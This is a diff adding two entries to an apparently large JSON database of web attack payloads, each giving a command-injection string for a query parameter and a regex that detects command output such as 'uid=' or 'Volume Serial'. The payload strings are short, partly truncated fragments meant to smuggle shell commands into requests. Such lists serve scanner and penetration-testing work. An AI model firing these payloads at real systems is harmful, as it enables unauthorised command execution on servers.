@@ -126586,5 +126586,27 @@
       "expected_status_code": 200,
       "success_regex": "uid=|gid=|Microsoft Windows|Volume Serial"
     }
+  },
+  {
+    "payload_id": "OWP-474911",
+    "vulnerability_category": "Injection (Command Injection)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "&wait)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "uid=|gid=|Microsoft Windows|Volume Serial"
+    }
+  },
+  {
+    "payload_id": "OWP-474912",
+    "vulnerability_category": "Injection (Command Injection)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "$(cut -c$i-$((i+",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "uid=|gid=|Microsoft Windows|Volume Serial"
+    }
   }
 ]
